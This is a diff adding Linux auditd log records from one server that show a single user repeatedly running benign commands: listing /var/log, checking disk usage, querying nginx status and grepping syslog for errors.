@@ -1,0 +1,294 @@
+type=SYSCALL msg=audit(1807689617.934:1001): arch=c000003e syscall=59 success=yes exit=0 ppid=2398 pid=7858 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="ls" exe="/usr/bin/ls" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807689617.934:1001): argc=3 a0="ls" a1="-la" a2="/var/log"
+type=SYSCALL msg=audit(1807689618.153:1002): arch=c000003e syscall=59 success=yes exit=0 ppid=1956 pid=4651 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="df" exe="/usr/bin/df" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807689618.153:1002): argc=2 a0="df" a1="-h"
+type=SYSCALL msg=audit(1807689637.777:1003): arch=c000003e syscall=59 success=yes exit=0 ppid=1820 pid=3383 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="df" exe="/usr/bin/df" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807689637.777:1003): argc=2 a0="df" a1="-h"
+type=SYSCALL msg=audit(1807689655.655:1004): arch=c000003e syscall=59 success=yes exit=0 ppid=2599 pid=4099 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="ls" exe="/usr/bin/ls" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807689655.655:1004): argc=3 a0="ls" a1="-la" a2="/var/log"
+type=SYSCALL msg=audit(1807689678.403:1005): arch=c000003e syscall=59 success=yes exit=0 ppid=1302 pid=4934 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="df" exe="/usr/bin/df" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807689678.403:1005): argc=2 a0="df" a1="-h"
+type=SYSCALL msg=audit(1807689683.378:1006): arch=c000003e syscall=59 success=yes exit=0 ppid=1300 pid=3994 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="df" exe="/usr/bin/df" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807689683.378:1006): argc=2 a0="df" a1="-h"
+type=SYSCALL msg=audit(1807689701.872:1007): arch=c000003e syscall=59 success=yes exit=0 ppid=1497 pid=4213 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="df" exe="/usr/bin/df" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807689701.872:1007): argc=2 a0="df" a1="-h"
+type=SYSCALL msg=audit(1807689723.802:1008): arch=c000003e syscall=59 success=yes exit=0 ppid=2177 pid=4425 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="systemctl" exe="/usr/bin/systemctl" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807689723.802:1008): argc=3 a0="systemctl" a1="status" a2="nginx"
+type=SYSCALL msg=audit(1807689740.717:1009): arch=c000003e syscall=59 success=yes exit=0 ppid=978 pid=7784 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="grep" exe="/usr/bin/grep" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807689740.717:1009): argc=3 a0="grep" a1="error" a2="/var/log/syslog"
+type=SYSCALL msg=audit(1807689766.170:1010): arch=c000003e syscall=59 success=yes exit=0 ppid=2599 pid=3223 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="systemctl" exe="/usr/bin/systemctl" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807689766.170:1010): argc=3 a0="systemctl" a1="status" a2="nginx"
+type=SYSCALL msg=audit(1807689771.409:1011): arch=c000003e syscall=59 success=yes exit=0 ppid=1761 pid=4946 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="ls" exe="/usr/bin/ls" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807689771.409:1011): argc=3 a0="ls" a1="-la" a2="/var/log"
+type=SYSCALL msg=audit(1807689794.163:1012): arch=c000003e syscall=59 success=yes exit=0 ppid=1612 pid=3190 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="ls" exe="/usr/bin/ls" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807689794.163:1012): argc=3 a0="ls" a1="-la" a2="/var/log"
+type=SYSCALL msg=audit(1807689800.057:1013): arch=c000003e syscall=59 success=yes exit=0 ppid=2523 pid=7808 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="grep" exe="/usr/bin/grep" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807689800.057:1013): argc=3 a0="grep" a1="error" a2="/var/log/syslog"
+type=SYSCALL msg=audit(1807689825.374:1014): arch=c000003e syscall=59 success=yes exit=0 ppid=2672 pid=6885 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="ls" exe="/usr/bin/ls" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807689825.374:1014): argc=3 a0="ls" a1="-la" a2="/var/log"
+type=SYSCALL msg=audit(1807689847.984:1015): arch=c000003e syscall=59 success=yes exit=0 ppid=1088 pid=3852 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="grep" exe="/usr/bin/grep" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807689847.984:1015): argc=3 a0="grep" a1="error" a2="/var/log/syslog"
+type=SYSCALL msg=audit(1807689865.144:1016): arch=c000003e syscall=59 success=yes exit=0 ppid=1082 pid=5759 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="ls" exe="/usr/bin/ls" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807689865.144:1016): argc=3 a0="ls" a1="-la" a2="/var/log"
+type=SYSCALL msg=audit(1807689884.248:1017): arch=c000003e syscall=59 success=yes exit=0 ppid=1680 pid=7614 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="df" exe="/usr/bin/df" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807689884.248:1017): argc=2 a0="df" a1="-h"
+type=SYSCALL msg=audit(1807689908.670:1018): arch=c000003e syscall=59 success=yes exit=0 ppid=2525 pid=8708 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="ls" exe="/usr/bin/ls" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807689908.670:1018): argc=3 a0="ls" a1="-la" a2="/var/log"
+type=SYSCALL msg=audit(1807689937.565:1019): arch=c000003e syscall=59 success=yes exit=0 ppid=2089 pid=6368 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="df" exe="/usr/bin/df" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807689937.565:1019): argc=2 a0="df" a1="-h"
+type=SYSCALL msg=audit(1807689961.639:1020): arch=c000003e syscall=59 success=yes exit=0 ppid=1000 pid=5298 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="systemctl" exe="/usr/bin/systemctl" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807689961.639:1020): argc=3 a0="systemctl" a1="status" a2="nginx"
+type=SYSCALL msg=audit(1807689987.293:1021): arch=c000003e syscall=59 success=yes exit=0 ppid=1240 pid=8265 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="ls" exe="/usr/bin/ls" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807689987.293:1021): argc=3 a0="ls" a1="-la" a2="/var/log"
+type=SYSCALL msg=audit(1807689988.702:1022): arch=c000003e syscall=59 success=yes exit=0 ppid=1301 pid=5963 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="ls" exe="/usr/bin/ls" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807689988.702:1022): argc=3 a0="ls" a1="-la" a2="/var/log"
+type=SYSCALL msg=audit(1807690013.582:1023): arch=c000003e syscall=59 success=yes exit=0 ppid=2214 pid=4415 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="ls" exe="/usr/bin/ls" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807690013.582:1023): argc=3 a0="ls" a1="-la" a2="/var/log"
+type=SYSCALL msg=audit(1807690035.445:1024): arch=c000003e syscall=59 success=yes exit=0 ppid=2160 pid=7456 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="df" exe="/usr/bin/df" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807690035.445:1024): argc=2 a0="df" a1="-h"
+type=SYSCALL msg=audit(1807690037.504:1025): arch=c000003e syscall=59 success=yes exit=0 ppid=2774 pid=5475 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="ls" exe="/usr/bin/ls" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807690037.504:1025): argc=3 a0="ls" a1="-la" a2="/var/log"
+type=SYSCALL msg=audit(1807690053.356:1026): arch=c000003e syscall=59 success=yes exit=0 ppid=2364 pid=4582 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="grep" exe="/usr/bin/grep" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807690053.356:1026): argc=3 a0="grep" a1="error" a2="/var/log/syslog"
+type=SYSCALL msg=audit(1807690072.603:1027): arch=c000003e syscall=59 success=yes exit=0 ppid=2310 pid=3367 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="df" exe="/usr/bin/df" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807690072.603:1027): argc=2 a0="df" a1="-h"
+type=SYSCALL msg=audit(1807690101.935:1028): arch=c000003e syscall=59 success=yes exit=0 ppid=1669 pid=4202 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="ls" exe="/usr/bin/ls" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807690101.935:1028): argc=3 a0="ls" a1="-la" a2="/var/log"
+type=SYSCALL msg=audit(1807690125.044:1029): arch=c000003e syscall=59 success=yes exit=0 ppid=2270 pid=5216 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="systemctl" exe="/usr/bin/systemctl" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807690125.044:1029): argc=3 a0="systemctl" a1="status" a2="nginx"
+type=SYSCALL msg=audit(1807690136.303:1030): arch=c000003e syscall=59 success=yes exit=0 ppid=1928 pid=5295 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="grep" exe="/usr/bin/grep" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807690136.303:1030): argc=3 a0="grep" a1="error" a2="/var/log/syslog"
+type=SYSCALL msg=audit(1807690160.930:1031): arch=c000003e syscall=59 success=yes exit=0 ppid=1333 pid=6734 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="systemctl" exe="/usr/bin/systemctl" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807690160.930:1031): argc=3 a0="systemctl" a1="status" a2="nginx"
+type=SYSCALL msg=audit(1807690166.975:1032): arch=c000003e syscall=59 success=yes exit=0 ppid=2303 pid=5031 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="grep" exe="/usr/bin/grep" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807690166.975:1032): argc=3 a0="grep" a1="error" a2="/var/log/syslog"
+type=SYSCALL msg=audit(1807690180.744:1033): arch=c000003e syscall=59 success=yes exit=0 ppid=2635 pid=5480 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="ls" exe="/usr/bin/ls" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807690180.744:1033): argc=3 a0="ls" a1="-la" a2="/var/log"
+type=SYSCALL msg=audit(1807690191.948:1034): arch=c000003e syscall=59 success=yes exit=0 ppid=2243 pid=4879 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="systemctl" exe="/usr/bin/systemctl" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807690191.948:1034): argc=3 a0="systemctl" a1="status" a2="nginx"
+type=SYSCALL msg=audit(1807690204.658:1035): arch=c000003e syscall=59 success=yes exit=0 ppid=1650 pid=5857 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="grep" exe="/usr/bin/grep" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807690204.658:1035): argc=3 a0="grep" a1="error" a2="/var/log/syslog"
+type=SYSCALL msg=audit(1807690222.720:1036): arch=c000003e syscall=59 success=yes exit=0 ppid=2339 pid=6173 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="df" exe="/usr/bin/df" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807690222.720:1036): argc=2 a0="df" a1="-h"
+type=SYSCALL msg=audit(1807690231.509:1037): arch=c000003e syscall=59 success=yes exit=0 ppid=1164 pid=3692 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="ls" exe="/usr/bin/ls" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807690231.509:1037): argc=3 a0="ls" a1="-la" a2="/var/log"
+type=SYSCALL msg=audit(1807690249.900:1038): arch=c000003e syscall=59 success=yes exit=0 ppid=1051 pid=7575 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="systemctl" exe="/usr/bin/systemctl" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807690249.900:1038): argc=3 a0="systemctl" a1="status" a2="nginx"
+type=SYSCALL msg=audit(1807690250.231:1039): arch=c000003e syscall=59 success=yes exit=0 ppid=2454 pid=8789 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="systemctl" exe="/usr/bin/systemctl" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807690250.231:1039): argc=3 a0="systemctl" a1="status" a2="nginx"
+type=SYSCALL msg=audit(1807690250.570:1040): arch=c000003e syscall=59 success=yes exit=0 ppid=2985 pid=3274 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="systemctl" exe="/usr/bin/systemctl" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807690250.570:1040): argc=3 a0="systemctl" a1="status" a2="nginx"
+type=SYSCALL msg=audit(1807690274.799:1041): arch=c000003e syscall=59 success=yes exit=0 ppid=1660 pid=3496 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="df" exe="/usr/bin/df" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807690274.799:1041): argc=2 a0="df" a1="-h"
+type=SYSCALL msg=audit(1807690292.235:1042): arch=c000003e syscall=59 success=yes exit=0 ppid=1624 pid=5287 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="grep" exe="/usr/bin/grep" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807690292.235:1042): argc=3 a0="grep" a1="error" a2="/var/log/syslog"
+type=SYSCALL msg=audit(1807690318.704:1043): arch=c000003e syscall=59 success=yes exit=0 ppid=2037 pid=8256 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="ls" exe="/usr/bin/ls" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807690318.704:1043): argc=3 a0="ls" a1="-la" a2="/var/log"
+type=SYSCALL msg=audit(1807690338.846:1044): arch=c000003e syscall=59 success=yes exit=0 ppid=2246 pid=3301 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="df" exe="/usr/bin/df" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807690338.846:1044): argc=2 a0="df" a1="-h"
+type=SYSCALL msg=audit(1807690363.763:1045): arch=c000003e syscall=59 success=yes exit=0 ppid=1414 pid=8187 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="systemctl" exe="/usr/bin/systemctl" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807690363.763:1045): argc=3 a0="systemctl" a1="status" a2="nginx"
+type=SYSCALL msg=audit(1807690392.587:1046): arch=c000003e syscall=59 success=yes exit=0 ppid=1913 pid=7778 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="systemctl" exe="/usr/bin/systemctl" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807690392.587:1046): argc=3 a0="systemctl" a1="status" a2="nginx"
+type=SYSCALL msg=audit(1807690405.351:1047): arch=c000003e syscall=59 success=yes exit=0 ppid=1526 pid=6905 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="df" exe="/usr/bin/df" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807690405.351:1047): argc=2 a0="df" a1="-h"
+type=SYSCALL msg=audit(1807690414.345:1048): arch=c000003e syscall=59 success=yes exit=0 ppid=931 pid=6807 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="ls" exe="/usr/bin/ls" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807690414.345:1048): argc=3 a0="ls" a1="-la" a2="/var/log"
+type=SYSCALL msg=audit(1807690422.622:1049): arch=c000003e syscall=59 success=yes exit=0 ppid=1165 pid=7095 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="grep" exe="/usr/bin/grep" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807690422.622:1049): argc=3 a0="grep" a1="error" a2="/var/log/syslog"
+type=SYSCALL msg=audit(1807690425.960:1050): arch=c000003e syscall=59 success=yes exit=0 ppid=2808 pid=7016 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="ls" exe="/usr/bin/ls" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807690425.960:1050): argc=3 a0="ls" a1="-la" a2="/var/log"
+type=SYSCALL msg=audit(1807690430.896:1051): arch=c000003e syscall=59 success=yes exit=0 ppid=1240 pid=5608 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="systemctl" exe="/usr/bin/systemctl" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807690430.896:1051): argc=3 a0="systemctl" a1="status" a2="nginx"
+type=SYSCALL msg=audit(1807690437.524:1052): arch=c000003e syscall=59 success=yes exit=0 ppid=1781 pid=7688 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="systemctl" exe="/usr/bin/systemctl" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807690437.524:1052): argc=3 a0="systemctl" a1="status" a2="nginx"
+type=SYSCALL msg=audit(1807690459.817:1053): arch=c000003e syscall=59 success=yes exit=0 ppid=2855 pid=6134 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="grep" exe="/usr/bin/grep" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807690459.817:1053): argc=3 a0="grep" a1="error" a2="/var/log/syslog"
+type=SYSCALL msg=audit(1807690467.263:1054): arch=c000003e syscall=59 success=yes exit=0 ppid=2050 pid=5375 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="grep" exe="/usr/bin/grep" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807690467.263:1054): argc=3 a0="grep" a1="error" a2="/var/log/syslog"
+type=SYSCALL msg=audit(1807690470.229:1055): arch=c000003e syscall=59 success=yes exit=0 ppid=2974 pid=7974 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="ls" exe="/usr/bin/ls" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807690470.229:1055): argc=3 a0="ls" a1="-la" a2="/var/log"
+type=SYSCALL msg=audit(1807690470.345:1056): arch=c000003e syscall=59 success=yes exit=0 ppid=2622 pid=3258 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="ls" exe="/usr/bin/ls" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807690470.345:1056): argc=3 a0="ls" a1="-la" a2="/var/log"
+type=SYSCALL msg=audit(1807690476.805:1057): arch=c000003e syscall=59 success=yes exit=0 ppid=1684 pid=3505 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="df" exe="/usr/bin/df" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807690476.805:1057): argc=2 a0="df" a1="-h"
+type=SYSCALL msg=audit(1807690497.616:1058): arch=c000003e syscall=59 success=yes exit=0 ppid=950 pid=3351 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="systemctl" exe="/usr/bin/systemctl" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807690497.616:1058): argc=3 a0="systemctl" a1="status" a2="nginx"
+type=SYSCALL msg=audit(1807690506.680:1059): arch=c000003e syscall=59 success=yes exit=0 ppid=1213 pid=3338 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="df" exe="/usr/bin/df" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807690506.680:1059): argc=2 a0="df" a1="-h"
+type=SYSCALL msg=audit(1807690536.463:1060): arch=c000003e syscall=59 success=yes exit=0 ppid=1412 pid=6372 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="ls" exe="/usr/bin/ls" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807690536.463:1060): argc=3 a0="ls" a1="-la" a2="/var/log"
+type=SYSCALL msg=audit(1807690564.406:1061): arch=c000003e syscall=59 success=yes exit=0 ppid=2173 pid=5983 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="df" exe="/usr/bin/df" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807690564.406:1061): argc=2 a0="df" a1="-h"
+type=SYSCALL msg=audit(1807690567.364:1062): arch=c000003e syscall=59 success=yes exit=0 ppid=2841 pid=5523 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="ls" exe="/usr/bin/ls" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807690567.364:1062): argc=3 a0="ls" a1="-la" a2="/var/log"
+type=SYSCALL msg=audit(1807690571.184:1063): arch=c000003e syscall=59 success=yes exit=0 ppid=2971 pid=3767 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="df" exe="/usr/bin/df" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807690571.184:1063): argc=2 a0="df" a1="-h"
+type=SYSCALL msg=audit(1807690596.460:1064): arch=c000003e syscall=59 success=yes exit=0 ppid=1675 pid=3208 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="df" exe="/usr/bin/df" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807690596.460:1064): argc=2 a0="df" a1="-h"
+type=SYSCALL msg=audit(1807690621.721:1065): arch=c000003e syscall=59 success=yes exit=0 ppid=1218 pid=4188 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="grep" exe="/usr/bin/grep" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807690621.721:1065): argc=3 a0="grep" a1="error" a2="/var/log/syslog"
+type=SYSCALL msg=audit(1807690639.454:1066): arch=c000003e syscall=59 success=yes exit=0 ppid=1526 pid=8495 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="df" exe="/usr/bin/df" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807690639.454:1066): argc=2 a0="df" a1="-h"
+type=SYSCALL msg=audit(1807690663.012:1067): arch=c000003e syscall=59 success=yes exit=0 ppid=2777 pid=4789 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="systemctl" exe="/usr/bin/systemctl" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807690663.012:1067): argc=3 a0="systemctl" a1="status" a2="nginx"
+type=SYSCALL msg=audit(1807690671.280:1068): arch=c000003e syscall=59 success=yes exit=0 ppid=1181 pid=7263 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="df" exe="/usr/bin/df" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807690671.280:1068): argc=2 a0="df" a1="-h"
+type=SYSCALL msg=audit(1807690694.025:1069): arch=c000003e syscall=59 success=yes exit=0 ppid=2219 pid=3708 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="grep" exe="/usr/bin/grep" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807690694.025:1069): argc=3 a0="grep" a1="error" a2="/var/log/syslog"
+type=SYSCALL msg=audit(1807690695.860:1070): arch=c000003e syscall=59 success=yes exit=0 ppid=2427 pid=6432 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="systemctl" exe="/usr/bin/systemctl" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807690695.860:1070): argc=3 a0="systemctl" a1="status" a2="nginx"
+type=SYSCALL msg=audit(1807690717.751:1071): arch=c000003e syscall=59 success=yes exit=0 ppid=1273 pid=4445 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="df" exe="/usr/bin/df" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807690717.751:1071): argc=2 a0="df" a1="-h"
+type=SYSCALL msg=audit(1807690747.631:1072): arch=c000003e syscall=59 success=yes exit=0 ppid=2843 pid=4929 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="df" exe="/usr/bin/df" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807690747.631:1072): argc=2 a0="df" a1="-h"
+type=SYSCALL msg=audit(1807690766.486:1073): arch=c000003e syscall=59 success=yes exit=0 ppid=1191 pid=7352 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="grep" exe="/usr/bin/grep" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807690766.486:1073): argc=3 a0="grep" a1="error" a2="/var/log/syslog"
+type=SYSCALL msg=audit(1807690776.694:1074): arch=c000003e syscall=59 success=yes exit=0 ppid=1021 pid=3834 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="grep" exe="/usr/bin/grep" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807690776.694:1074): argc=3 a0="grep" a1="error" a2="/var/log/syslog"
+type=SYSCALL msg=audit(1807690786.602:1075): arch=c000003e syscall=59 success=yes exit=0 ppid=910 pid=6466 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="grep" exe="/usr/bin/grep" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807690786.602:1075): argc=3 a0="grep" a1="error" a2="/var/log/syslog"
+type=SYSCALL msg=audit(1807690803.969:1076): arch=c000003e syscall=59 success=yes exit=0 ppid=2459 pid=4329 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="df" exe="/usr/bin/df" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807690803.969:1076): argc=2 a0="df" a1="-h"
+type=SYSCALL msg=audit(1807690812.322:1077): arch=c000003e syscall=59 success=yes exit=0 ppid=1295 pid=4395 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="ls" exe="/usr/bin/ls" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807690812.322:1077): argc=3 a0="ls" a1="-la" a2="/var/log"
+type=SYSCALL msg=audit(1807690836.351:1078): arch=c000003e syscall=59 success=yes exit=0 ppid=2557 pid=7083 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="ls" exe="/usr/bin/ls" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807690836.351:1078): argc=3 a0="ls" a1="-la" a2="/var/log"
+type=SYSCALL msg=audit(1807690837.580:1079): arch=c000003e syscall=59 success=yes exit=0 ppid=2788 pid=4175 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="df" exe="/usr/bin/df" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807690837.580:1079): argc=2 a0="df" a1="-h"
+type=SYSCALL msg=audit(1807690854.925:1080): arch=c000003e syscall=59 success=yes exit=0 ppid=1030 pid=7224 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="ls" exe="/usr/bin/ls" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807690854.925:1080): argc=3 a0="ls" a1="-la" a2="/var/log"
+type=SYSCALL msg=audit(1807690861.995:1081): arch=c000003e syscall=59 success=yes exit=0 ppid=2102 pid=5069 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="ls" exe="/usr/bin/ls" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807690861.995:1081): argc=3 a0="ls" a1="-la" a2="/var/log"
+type=SYSCALL msg=audit(1807690863.188:1082): arch=c000003e syscall=59 success=yes exit=0 ppid=2733 pid=8861 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="grep" exe="/usr/bin/grep" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807690863.188:1082): argc=3 a0="grep" a1="error" a2="/var/log/syslog"
+type=SYSCALL msg=audit(1807690881.792:1083): arch=c000003e syscall=59 success=yes exit=0 ppid=1768 pid=8848 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="df" exe="/usr/bin/df" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807690881.792:1083): argc=2 a0="df" a1="-h"
+type=SYSCALL msg=audit(1807690899.047:1084): arch=c000003e syscall=59 success=yes exit=0 ppid=904 pid=3165 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="df" exe="/usr/bin/df" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807690899.047:1084): argc=2 a0="df" a1="-h"
+type=SYSCALL msg=audit(1807690922.679:1085): arch=c000003e syscall=59 success=yes exit=0 ppid=2244 pid=6662 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="systemctl" exe="/usr/bin/systemctl" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807690922.679:1085): argc=3 a0="systemctl" a1="status" a2="nginx"
+type=SYSCALL msg=audit(1807690938.685:1086): arch=c000003e syscall=59 success=yes exit=0 ppid=2113 pid=5430 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="grep" exe="/usr/bin/grep" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807690938.685:1086): argc=3 a0="grep" a1="error" a2="/var/log/syslog"
